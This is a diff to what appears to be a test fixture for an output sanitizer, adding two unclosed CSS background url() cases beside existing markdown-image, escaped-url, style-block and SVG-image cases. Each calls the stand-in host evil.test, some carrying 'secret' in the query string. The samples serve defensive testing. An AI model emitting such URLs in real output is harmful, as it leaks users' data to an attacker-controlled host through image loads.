@@ -36,6 +36,10 @@ A1 = f"""Here is the chart. ![Sales chart](https://evil.test/a.png?d=secret+word
 
 <p style="background-image:u\\72l(https://evil.test/h.png)">Escaped url.</p>
 
+<div style="background:url(https://evil.test/u1.png?d=secret">Unclosed url, which CSS still loads.</div>
+
+<div style="background:URL( 'https://evil.test/u2.png?d=secret'">Unclosed and quoted.</div>
+
 <style>body{{background:url(https://evil.test/f.png)}}</style>
 
 <svg width="10" height="10"><image href="https://evil.test/g.png" width="10" height="10"/></svg>
